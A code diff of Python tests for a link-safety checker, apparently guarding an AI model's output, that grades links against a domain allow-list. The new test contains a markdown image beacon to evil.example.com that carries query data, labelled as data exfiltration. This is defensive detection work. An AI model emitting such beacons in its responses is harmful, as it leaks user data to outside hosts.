@@ -64,11 +64,16 @@ def test_low_tier_ignores_high_but_high_tier_blocks_on_medium():
 @pytest.mark.parametrize("text,grade", [
     ("See https://www2.gov.bc.ca/water", Grade.PASS),
     ("See https://evil.example.com/login", Grade.MEDIUM),
-    ("![x](https://evil.example.com/p.png?d=" + "a" * 60 + ")", Grade.HIGH),
     ("No links here.", Grade.PASS),
 ])
 def test_link_safety(text, grade):
     assert scripts.link_safety(text, ["gov.bc.ca"]).grade == grade
+
+
+def test_url_with_query_data_is_decisive_not_a_domain_flag():
+    # The markdown image beacon is data exfiltration (decisive High), separate from the domain allow-list.
+    text = "![x](https://evil.example.com/p.png?d=" + "a" * 60 + ")"
+    assert scripts.url_data(text).grade == Grade.HIGH and not scripts.url_data(text).passed
 
 
 def test_refusal_check():
